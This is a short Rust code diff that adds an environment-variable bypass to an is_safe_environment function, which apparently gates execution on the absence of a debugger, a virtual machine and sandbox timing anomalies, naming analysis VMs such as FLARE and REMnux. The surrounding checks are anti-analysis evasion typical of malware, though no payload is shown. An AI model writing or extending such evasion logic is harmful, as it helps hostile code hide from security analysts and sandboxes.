@@ -3,7 +3,16 @@ use windows_sys::Win32::System::SystemInformation::*;
 use windows_sys::Win32::System::Threading::*;
 use windows_sys::Win32::Foundation::*;
 
+/// Check if we're in a safe environment to run.
+/// 
+/// If the environment variable `PC_LAB` is set to "1", all checks are bypassed.
+/// This allows running on analysis VMs (FLARE, REMnux, etc.) for testing.
 pub fn is_safe_environment() -> bool {
+    // Lab mode bypass — set PC_LAB=1 on your test VM
+    if std::env::var("PC_LAB").unwrap_or_default() == "1" {
+        return true;
+    }
+
     !debugger_present()
         && !vm_detected()
         && !sandbox_timing()
